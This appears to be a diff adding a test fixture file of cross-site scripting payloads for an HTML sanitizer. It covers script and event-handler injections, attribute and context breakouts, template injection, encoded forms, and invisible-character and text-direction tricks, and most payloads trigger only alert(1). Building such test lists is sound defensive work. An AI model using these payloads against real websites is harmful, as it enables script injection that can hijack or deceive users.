@@ -1,0 +1,43 @@
+# SPDX-FileCopyrightText: Benjamín Peker and Aztarn contributors
+# SPDX-License-Identifier: AGPL-3.0-or-later
+# Elements
+<script>alert(1)</script>
+</script><script>alert(1)</script>
+<ScRiPt/x>alert(1)</sCrIpT >
+<img src=x onerror=alert(1)>
+<svg onload=alert(1)>
+<svg/onload=alert`1`>
+<svg><script href="data:,alert(1)"/></svg>
+<math><mtext></table><mglyph><style><img src=x onerror=alert(1)></style></mglyph></mtext></math>
+<iframe srcdoc="<script>alert(1)</script>"></iframe>
+<object data="javascript:alert(1)"></object>
+<details open ontoggle=alert(1)>x</details>
+<input autofocus onfocus=alert(1)>
+<style>@import "x.css";*{display:none}</style>
+<base href="https://example.org/">
+<meta http-equiv="refresh" content="0;url=https://example.org/">
+<form action="https://example.org/"><button>x</button></form>
+<a href="javascript:alert(1)">x</a>
+# The end of an attribute, of a title, of a comment and of a text area
+"><img src=x onerror=alert(1)>
+'><img src=x onerror=alert(1)>
+" autofocus onfocus="alert(1)
+' onmouseover='alert(1)' style='position:fixed;inset:0
+</title><script>alert(1)</script>
+</textarea><script>alert(1)</script>
+--><script>alert(1)</script><!--
+# Inside a script, a template or an address
+';alert(1);//
+\";alert(1);//
+${alert(1)}
+{{constructor.constructor('alert(1)')()}}
+javascript:alert(1)
+//example.org/x
+# Already encoded
+&lt;script&gt;alert(1)&lt;/script&gt;
+&#60;img src=x onerror=alert(1)&#62;
+%3Cscript%3Ealert(1)%3C/script%3E
+\u003cimg src=x onerror=alert(1)\u003e
+# Direction of the text and characters that are not seen
+‮>)1(trela=rorreno x=crs gmi<‬
+<scr​ipt>alert(1)</scr​ipt>
